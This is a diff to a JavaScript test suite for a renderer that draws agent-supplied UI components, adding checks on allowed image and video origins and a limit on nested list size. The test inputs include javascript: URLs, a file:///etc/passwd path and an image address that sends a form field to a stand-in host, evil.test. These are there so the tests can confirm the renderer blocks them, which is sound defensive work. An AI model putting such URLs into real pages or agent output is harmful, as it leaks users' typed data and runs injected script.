@@ -129,25 +129,42 @@ describe("drawing", () => {
 });
 
 describe("addresses", () => {
-    it("loads only http, https and data:image, and never a script URL", async () => {
+    it("loads only this page's own origin and data:image, and never a script URL", async () => {
         await show([agent.createSurface("s", [
             ui.Column("root", { children: ["ok", "js", "data", "file", "video", "audio"] }),
-            ui.Image("ok", { url: "https://cdn.test/a.png", description: "A" }),
+            ui.Image("ok", { url: "https://app.test/a.png", description: "A" }),
             ui.Image("js", { url: "javascript:alert(1)" }),
             ui.Image("data", { url: "data:image/png;base64,AAAA" }),
             ui.Image("file", { url: "file:///etc/passwd" }),
-            ui.Video("video", { url: "https://cdn.test/v.mp4", posterUrl: "javascript:alert(2)" }),
+            ui.Video("video", { url: "https://app.test/v.mp4", posterUrl: "javascript:alert(2)" }),
             ui.AudioPlayer("audio", { url: "data:audio/mp3;base64,AAAA", description: "Track" }),
         ])]);
         const src = (id) => $(`[data-a2ui-id=${id}]`).getAttribute("src");
-        assert.equal(src("ok"), "https://cdn.test/a.png");
+        assert.equal(src("ok"), "https://app.test/a.png");
         assert.equal($("[data-a2ui-id=ok]").alt, "A");
         assert.equal(src("js"), null);
         assert.equal(src("data"), "data:image/png;base64,AAAA");
         assert.equal(src("file"), null);
-        assert.equal(src("video"), "https://cdn.test/v.mp4");
+        assert.equal(src("video"), "https://app.test/v.mp4");
         assert.equal($("[data-a2ui-id=video]").getAttribute("poster"), null);
         assert.equal($("audio").getAttribute("src"), null, "data: is for pictures only");
+    });
+
+    it("sends nothing to another host unless the page names it, even with typed text in the address", async () => {
+        const surface = () => agent.createSurface("s", [
+            ui.Column("root", { children: ["lit", "leak"] }),
+            ui.Image("lit", { url: "https://cdn.test/a.png" }),
+            ui.Image("leak", { url: format("https://evil.test/p?q=${/form/name}") }),
+        ], { dataModel: { form: { name: "secret" } } });
+        await show([surface()]);
+        assert.equal($("[data-a2ui-id=lit]").getAttribute("src"), null);
+        assert.equal($("[data-a2ui-id=leak]").getAttribute("src"), null);
+        mounted.destroy();
+        mounted = mountSurfaces({ container, store, allowedOrigins: ["https://cdn.test"] });
+        await show([agent.deleteSurface("s")]);
+        await show([surface()]);
+        assert.equal($("[data-a2ui-id=lit]").getAttribute("src"), "https://cdn.test/a.png");
+        assert.equal($("[data-a2ui-id=leak]").getAttribute("src"), null);
     });
 
     it("lets the page decide with urlPolicy", async () => {
@@ -346,6 +363,17 @@ describe("lists and layout", () => {
         const rows = Array.from({ length: 800 }, (_, i) => ({ id: String(i), title: `T${i}` }));
         await show([agent.createSurface("big", [ui.List("root", { children: { componentId: "t", path: "/rows" } }), ui.Text("t", { text: path("title") })], { dataModel: { rows } })]);
         assert.equal($$("[data-a2ui-id=t]").length, 500);
+    });
+
+    it("stops a list of lists at a fixed number of components in one draw", async () => {
+        const rows = Array.from({ length: 200 }, () => ({ cells: Array.from({ length: 200 }, (_, i) => ({ v: String(i) })) }));
+        await show([agent.createSurface("grid", [
+            ui.List("root", { children: { componentId: "row", path: "/rows" } }),
+            ui.List("row", { children: { componentId: "cell", path: "cells" } }),
+            ui.Text("cell", { text: path("v") }),
+        ], { dataModel: { rows } })]);
+        assert.ok($$("[data-a2ui-id]").length <= 5_000, "at most the allowance is drawn");
+        assert.ok($$(".a2ui-missing").length > 0, "what did not fit is shown as a placeholder");
     });
 
     it("switches tabs with the keyboard and keeps hidden panels' state", async () => {
